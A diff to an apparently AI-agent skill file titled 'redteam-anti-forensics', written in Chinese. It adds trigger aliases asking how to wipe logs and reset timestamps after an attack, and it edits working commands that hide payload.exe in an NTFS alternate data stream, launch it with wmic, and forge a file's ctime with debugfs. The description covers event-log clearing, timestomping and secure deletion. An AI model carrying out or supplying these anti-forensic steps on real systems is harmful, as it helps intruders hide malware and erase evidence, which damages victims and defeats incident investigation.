@@ -1,5 +1,6 @@
 ---
 name: redteam-anti-forensics
+aliases: ["打完怎么清日志", "windows事件日志怎么删", "时间戳怎么改回去", "痕迹清除要做哪些"]
 description: |
   红队反取证方法论：日志清理（Windows 事件日志/Linux syslog/journal）、
   时间戳篡改（Timestomp/touch -r/debugfs ctime）、文件系统反取证（NTFS ADS/安全删除）、
@@ -154,13 +155,13 @@ debugfs -w /dev/sda1 -R "set_inode_field /tmp/payload ctime 202501150830"
 
 ```cmd
 rem 隐藏 payload 到 ADS
-type payload.exe > C:\Users\Public\readme.txt:payload.exe
+type payload.exe > C:\Users\<USER>\readme.txt:payload.exe
 
 rem 从 ADS 执行
-wmic process call create "C:\Users\Public\readme.txt:payload.exe"
+wmic process call create "C:\Users\<USER>\readme.txt:payload.exe"
 
 rem 列出 ADS
-dir /r C:\Users\Public\readme.txt
+dir /r C:\Users\<USER>\readme.txt
 ```
 
 ### 安全删除
